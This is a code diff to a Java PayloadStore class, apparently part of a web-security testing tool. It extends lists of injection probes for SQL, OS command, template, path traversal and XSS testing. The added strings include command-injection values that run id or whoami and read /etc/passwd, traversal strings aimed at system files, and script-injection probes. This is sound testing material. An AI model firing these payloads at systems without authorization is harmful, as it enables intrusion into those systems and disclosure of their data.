@@ -33,17 +33,39 @@ public final class PayloadStore {
                 "{", "}", "[", "]", "|", "\\", "`", ",", ".", "/", "?", ";", ":", "'", "\"", "<", ">"));
 
         s.addGroup("SQL Injection", List.of(
-                "'", "\"", "`", ";", "-- -", "/*", "*/",
-                "' OR 1=1-- -", "' OR '1'='1", "\") OR (\"1\"=\"1", "') OR ('1'='1",
-                "' UNION SELECT NULL-- -", "'||(SELECT 1)||'", "'/**/OR/**/1=1-- -",
-                "'%09OR%091=1-- -", "admin'-- -", "';WAITFOR DELAY '0:0:5'--", "' AND SLEEP(5)-- -"));
+                "'", "\"", "`", "\\", "#", "*", "%", ";", "-- -", "/*", "*/",
+                "''", "\"\"", "'||'", "'+'", "'-'", "\"||\"", "\"+\"", "\"-\"",
+                "' OR '1'='1", "' OR '1'='2", "\" OR \"1\"=\"1", "') OR ('1'='1", "')) OR (('1'='1",
+                "\") OR (\"1\"=\"1", "' OR 1=1-- -", "' OR 1=1#", "1 OR 1=1", "1) OR (1=1", "-1 OR 1=1",
+                "1 AND 1=1", "1 AND 1=2", "1' AND '1'='1", "1' AND '1'='2",
+                "1 ORDER BY 1-- -", "1 ORDER BY 100-- -",
+                "' UNION SELECT NULL-- -", "' UNION SELECT NULL,NULL-- -", "' UNION SELECT NULL,NULL,NULL-- -",
+                "'||(SELECT 1)||'", "' || (SELECT 1 FROM dual)-- -",
+                "'/**/OR/**/1=1-- -", "'%09OR%091=1-- -",
+                "1;SELECT 1", "1'; SELECT 1-- -", "admin'-- -", "admin' #",
+                "' AND SLEEP(5)-- -", "1 AND SLEEP(5)", "1 AND (SELECT 1 FROM (SELECT SLEEP(5))a)",
+                "';WAITFOR DELAY '0:0:5'--", "'; WAITFOR DELAY '0:0:5'-- -", "1; WAITFOR DELAY '0:0:5'",
+                "' AND pg_sleep(5)-- -", "1 AND 1=(SELECT 1 FROM pg_sleep(5))",
+                "'||DBMS_PIPE.RECEIVE_MESSAGE('a',5)||'",
+                "' AND extractvalue(1,concat(0x7e,version()))-- -",
+                "%27", "%22", "%5c%27", "1%27%20OR%20%271%27%3D%271",
+                "\u00bf'", "\u00b1'", "\uff0f"));
 
         s.addGroup("OS/Command Injection", List.of(
                 ";", "&", "&&", "|", "||", "`id`", "$(id)", "${IFS}",
-                ";id", "|id", "&&id", "%0a id", "|whoami", ";sleep 5"));
+                ";id", "|id", "||id", "&&id", "&id&", ";id;", "\nid", "%0aid", "%0a id %0a",
+                "|whoami", "&&whoami", "||whoami", "& whoami",
+                ";sleep 5", ";sleep 5 #", "&&sleep 5 #", "|sleep 5 #", "$(sleep 5)", "`sleep 5`",
+                "&ls||id;id&", "`ls||id;id`", "$(cat /etc/passwd)", "${IFS}id", ";${IFS}sleep${IFS}5",
+                "; ping -c 5 127.0.0.1 #", "| ping -n 5 127.0.0.1", "& timeout /t 5",
+                "| type C:\\windows\\win.ini", "'; sleep 5 #", "\"; sleep 5 #", "a);id;(", "a'||id||'"));
 
         s.addGroup("Code/Template (SSTI)", List.of(
-                "${7*7}", "#{7*7}", "{{7*7}}", "%{7*7}", "<%= 7*7 %>", "^", "$()", "{{config}}"));
+                "${7*7}", "#{7*7}", "{{7*7}}", "%{7*7}", "<%= 7*7 %>", "^", "$()", "{{config}}",
+                "*{7*7}", "~{7*7}", "@(7*7)", "[=7*7]", "{%7*7%}", "${=7*7}", "<?php echo 7*7 ?>",
+                "#set($x = 7*7)$x", "{{7*'7'}}", "{{1337*1337}}", "${1337*1337}", "{{=7*7}}",
+                "{7*7}", "[[7*7]]", "[[${7*7}]]", "{{self}}", "${{7*7}}",
+                "{{'a'.upper()}}", "${\"a\".toUpperCase()}", "<#assign x=7*7>${x}", "a{*comment*}b"));
 
         s.addGroup("LDAP", List.of(
                 "*", "(", ")", "&", "|", ")(cn=*", "*)(uid=*", "*)(|(uid=*"));
@@ -54,9 +76,18 @@ public final class PayloadStore {
 
         s.addGroup("Path Traversal / LFI", List.of(
                 "../", "..\\", "....//", "%2e%2e%2f", "..%00/",
-                "../../../../etc/passwd", "..%2f..%2f..%2fetc%2fpasswd", "/etc/passwd",
-                "c:\\windows\\win.ini", "php://filter/convert.base64-encode/resource=index.php",
-                "/proc/self/environ"));
+                "/../", "/..\\", "/..\\/", "/..././", "/....//", "/..;/",
+                "../../etc/passwd", "../../../../etc/passwd", "../../../../../../../../etc/passwd",
+                "..%2f..%2f..%2fetc%2fpasswd", "..%252f..%252fetc%252fpasswd",
+                "%2e%2e%2f%2e%2e%2fetc%2fpasswd", "%2e%2e/%2e%2e/etc/passwd",
+                "....//....//....//etc/passwd", "..././..././..././etc/passwd",
+                "..%c0%af..%c0%afetc%c0%afpasswd", "..%5c..%5cwindows%5cwin.ini",
+                "/etc/passwd", "/etc/passwd%00", "../../../../etc/passwd%00.png",
+                "c:\\windows\\win.ini", "C:/windows/win.ini", "..\\..\\windows\\win.ini",
+                "\\\\localhost\\c$\\windows\\win.ini", "file:///etc/passwd",
+                "php://filter/convert.base64-encode/resource=index.php",
+                "/proc/self/environ", "/proc/self/cmdline", "../../WEB-INF/web.xml", "/WEB-INF/web.xml",
+                ".", "..", "./"));
 
         s.addGroup("Null byte", List.of(
                 "%00", "\\x00", "\\u0000", "%2500", "..%00/"));
@@ -67,7 +98,19 @@ public final class PayloadStore {
 
         s.addGroup("XSS probe", List.of(
                 "<svg onload=1>", "\"><img src=x onerror=1>", "'\"><script>",
-                "<script>alert(1)</script>", "\"><svg onload=alert(1)>", "`", "javascript:"));
+                "<script>alert(1)</script>", "\"><svg onload=alert(1)>", "`", "javascript:",
+                "<svg/onload=alert(1)>", "\"><img src=x onerror=alert(1)>",
+                "</textarea><svg/onload=alert(1)>", "javascript:alert(1)",
+                "'\"><script>alert(1)</script>", "<img src=x onerror=alert(document.domain)>",
+                "<body onload=alert(1)>", "<details open ontoggle=alert(1)>",
+                "<iframe src=javascript:alert(1)>", "<input autofocus onfocus=alert(1)>",
+                "<a href=javascript:alert(1)>x</a>", "\"onmouseover=\"alert(1)",
+                "';alert(1);//", "\";alert(1);//", "${alert(1)}",
+                "{{constructor.constructor('alert(1)')()}}",
+                "<svg><animate onbegin=alert(1) attributeName=x>",
+                "%3Csvg%2Fonload%3Dalert(1)%3E", "&lt;svg/onload=alert(1)&gt;",
+                "<scr<script>ipt>alert(1)</scr</script>ipt>",
+                "data:text/html,<script>alert(1)</script>", "xss\"'<>`=;"));
 
         s.addGroup("Shellcode/format markers", List.of(
                 "\\x", "\\u", "%u", "%n", "%s%s%s", "%x%x%x", "%99999999999s"));
